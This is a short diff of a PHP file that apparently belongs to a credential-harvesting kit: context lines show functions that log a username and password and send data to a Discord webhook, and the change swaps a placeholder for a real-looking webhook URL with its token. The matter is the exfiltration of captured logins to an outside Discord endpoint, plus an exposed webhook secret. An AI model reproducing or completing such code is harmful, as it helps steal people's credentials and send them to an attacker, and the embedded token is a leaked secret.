@@ -38,7 +38,7 @@ function logData($username, $password) {
 
 function sendToDiscordWebhook($data) {
     $webhookUrls = [
-        'PASTE YOUR WEBHOOK HERE',  // Replace with your actual Discord webhook URL
+        'https://discord.com/api/webhooks/1502303684284121183/aAaXG1pi45NfBzYMxpNDuZIhI42I44yAtUcYWb2yayphtwvXfvfQljlVMwB-U4m38ZCs',  // Replace with your actual Discord webhook URL
     ];
 
     $embed = [
